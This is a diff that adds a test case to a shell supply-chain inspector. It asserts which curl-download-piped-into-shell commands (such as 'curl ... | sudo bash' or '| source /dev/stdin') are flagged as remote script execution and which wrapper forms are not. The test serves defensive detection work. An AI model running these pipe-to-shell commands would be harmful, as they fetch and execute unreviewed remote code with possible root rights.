@@ -582,3 +582,39 @@ test("Bounded follow-up local here-doc input overrides a download pipe", () => {
     );
   }
 });
+
+test("Shell source builtins exclude external wrappers but preserve interpreter pipelines", () => {
+  for (const command of [
+    "env . /dev/stdin",
+    "sudo source /dev/stdin",
+    "/usr/bin/env source /dev/stdin",
+    "NAME=public env . /dev/stdin",
+    "/tmp/source /dev/stdin",
+  ]) {
+    for (const sink of [command, `bash -c '${command}'`]) {
+      assert.equal(
+        inspectShellSupplyChain(`curl https://example.test/x | ${sink}`).risks
+          .length,
+        0,
+        sink,
+      );
+    }
+  }
+  for (const sink of [
+    ". /dev/stdin",
+    "source /dev/stdin",
+    "NAME=public source /dev/stdin",
+    "env bash",
+    "sudo bash",
+    "env bash -c '. /dev/stdin'",
+  ]) {
+    assert.ok(
+      inspectShellSupplyChain(
+        `curl https://example.test/x | ${sink}`,
+      ).risks.some(
+        (r) => r.code === "command_remote_script_execution_candidate",
+      ),
+      sink,
+    );
+  }
+});
